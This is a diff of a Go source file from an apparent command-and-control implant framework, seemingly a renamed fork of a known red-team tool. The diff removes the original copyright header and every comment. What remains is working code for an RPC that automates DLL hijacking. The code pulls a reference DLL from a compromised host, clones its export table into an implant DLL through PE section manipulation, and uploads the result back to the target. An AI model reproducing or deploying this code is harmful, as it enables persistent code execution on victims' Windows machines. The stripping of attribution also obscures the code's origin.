@@ -1,22 +1,5 @@
 package rpc
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2021  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
 	"bytes"
@@ -42,7 +25,6 @@ import (
 	"github.com/cryptdefender3232/phantom/util/encoders"
 )
 
-// HijackDLL - RPC call to automatically perform DLL hijacking attacks
 func (rpc *Server) HijackDLL(ctx context.Context, req *clientpb.DllHijackReq) (*clientpb.DllHijack, error) {
 	var (
 		refDLL        []byte
@@ -65,7 +47,6 @@ func (rpc *Server) HijackDLL(ctx context.Context, req *clientpb.DllHijackReq) (*
 		))
 	}
 
-	// download reference DLL if we don't have one in the request
 	if len(req.ReferenceDLL) == 0 {
 		download, err := rpc.Download(context.Background(), &phantompb.DownloadReq{
 			Request: &commonpb.Request{
@@ -127,7 +108,6 @@ func (rpc *Server) HijackDLL(ctx context.Context, req *clientpb.DllHijackReq) (*
 		if err != nil {
 			return nil, rpcError(err)
 		}
-		// retrieve http c2 implant config
 		httpC2Config, err := db.LoadHTTPC2ConfigByName(p.Config.HTTPC2ConfigName)
 		if err != nil {
 			return nil, rpcError(err)
@@ -149,7 +129,6 @@ func (rpc *Server) HijackDLL(ctx context.Context, req *clientpb.DllHijackReq) (*
 		}
 		targetDLLData = req.TargetDLL
 	}
-	// call clone
 	result, err := cloneExports(targetDLLData, refDLL, req.ReferenceDLLPath)
 	if err != nil {
 		return resp, status.Error(codes.InvalidArgument, fmt.Sprintf("failed to clone exports: %s", err))
@@ -158,9 +137,7 @@ func (rpc *Server) HijackDLL(ctx context.Context, req *clientpb.DllHijackReq) (*
 	if err != nil {
 		return resp, status.Error(codes.Internal, fmt.Sprintf("failed to convert PE to bytes: %s", err))
 	}
-	// upload new dll
 	uploadGzip, _ := new(encoders.Gzip).Encode(targetBytes)
-	// upload to remote target
 	upload, err := rpc.Upload(context.Background(), &phantompb.UploadReq{
 		Encoder: "gzip",
 		Data:    uploadGzip,
@@ -182,27 +159,24 @@ func (rpc *Server) HijackDLL(ctx context.Context, req *clientpb.DllHijackReq) (*
 	return resp, nil
 }
 
-// -------- Utility functions
 
 const (
 	DEFAULT_CHARACTERISTICS = 0x40000040
 	SECTION_NAME            = 8
 )
 
-// exportDirectory - data directory definition for exported functions
-// without DllName to make it easier to use with binary.Read / binary.Write
 type exportDirectory struct {
-	ExportFlags       uint32 // reserved, must be zero
+	ExportFlags       uint32
 	TimeDateStamp     uint32
 	MajorVersion      uint16
 	MinorVersion      uint16
-	NameRVA           uint32 // pointer to the name of the DLL
+	NameRVA           uint32
 	OrdinalBase       uint32
 	NumberOfFunctions uint32
-	NumberOfNames     uint32 // also Ordinal Table Len
-	AddressTableAddr  uint32 // RVA of EAT, relative to image base
-	NameTableAddr     uint32 // RVA of export name pointer table, relative to image base
-	OrdinalTableAddr  uint32 // address of the ordinal table, relative to iamge base
+	NumberOfNames     uint32
+	AddressTableAddr  uint32
+	NameTableAddr     uint32
+	OrdinalTableAddr  uint32
 }
 
 func alignUp(value, align uint32) uint32 {
@@ -270,7 +244,6 @@ func addSection(peFile *pe.File, name string, size uint32) (*pe.Section, error) 
 	return newSection, nil
 }
 
-// cloneExports clones the export from referencePE to targetPE
 func cloneExports(targetPE []byte, referencePE []byte, refPath string) (*pe.File, error) {
 	var (
 		tgt                = bytes.NewReader(targetPE)
@@ -322,7 +295,6 @@ func cloneExports(targetPE []byte, referencePE []byte, refPath string) (*pe.File
 		return nil, err
 	}
 
-	// Update the export directory size and virtual address
 	switch hdr := (tgtFile.OptionalHeader).(type) {
 	case *pe.OptionalHeader32:
 		hdr.DataDirectory[0].VirtualAddress = newSection.VirtualAddress
@@ -335,40 +307,31 @@ func cloneExports(targetPE []byte, referencePE []byte, refPath string) (*pe.File
 	delta := newSection.VirtualAddress - refExportDirectory.VirtualAddress
 	exportDirOffset := refFile.RVAToFileOffset(refExportDirectory.VirtualAddress)
 	sectionData := make([]byte, newSection.Size)
-	// Write the new export table into the section
 	n := copy(sectionData, referencePE[exportDirOffset:exportDirOffset+refExportDirectory.Size])
 	if n < int(refExportDirectory.Size) {
 		return nil, fmt.Errorf("only copied %d bytes", n)
 	}
-	// Write the forward name block
 	n = copy(sectionData[refExportDirectory.Size:], forwardNameBlock)
 	if n < int(refExportDirectory.Size) {
 		return nil, fmt.Errorf("only copied %d bytes", n)
 	}
-	// Update the section data
 	sectionDataReader := bytes.NewReader(sectionData)
 	tgtFile.Section(newSection.Name).Replace(sectionDataReader, int64(len(sectionData)))
 
-	// Get the updated byte slice representation of the target file
 	tgtBytes, err := tgtFile.Bytes()
 	if err != nil {
 		return nil, err
 	}
 
-	// We're not using pe.ExportDirectory because it contains a string field (DllName)
-	// which makes it unusable with binary.Read, and I did not want to manually parse
-	// all the fields because I'm lazy.
 	newExportDirectory := exportDirectory{}
 	err = binary.Read(bytes.NewReader(tgtBytes[newSection.Offset:]), binary.LittleEndian, &newExportDirectory)
 	if err != nil {
 		return nil, err
 	}
-	// Update the export directory
 	newExportDirectory.AddressTableAddr += delta
 	newExportDirectory.NameTableAddr += delta
 	newExportDirectory.OrdinalTableAddr += delta
 
-	// Write it back to the target file byte slice
 	buf := new(bytes.Buffer)
 	err = binary.Write(buf, binary.LittleEndian, &newExportDirectory)
 	if err != nil {
@@ -379,7 +342,6 @@ func cloneExports(targetPE []byte, referencePE []byte, refPath string) (*pe.File
 		return nil, fmt.Errorf("only read %d bytes, expected %d", n, buf.Len())
 	}
 
-	// Link function addresses to forward names
 	forwardOffset := newSection.VirtualAddress + refExportDirectory.Size
 	rawAddressOfFunctions := tgtFile.RVAToFileOffset(newExportDirectory.AddressTableAddr)
 	for i := uint32(0); i < newExportDirectory.NumberOfFunctions; i++ {
@@ -389,13 +351,11 @@ func cloneExports(targetPE []byte, referencePE []byte, refPath string) (*pe.File
 		forwardOffset += uint32(len(forwardName) + 1)
 	}
 
-	// Apply delta to export names
 	rawAddressOfNames := tgtFile.RVAToFileOffset(newExportDirectory.NameTableAddr)
 	for i := uint32(0); i < newExportDirectory.NumberOfNames; i++ {
 		offset := rawAddressOfNames + (4 * i)
 		data := binary.LittleEndian.Uint32(tgtBytes[offset:])
 		binary.LittleEndian.PutUint32(tgtBytes[offset:], (data + delta))
 	}
-	// Return the new pe.File
 	return pe.NewFile(bytes.NewReader(tgtBytes))
 }
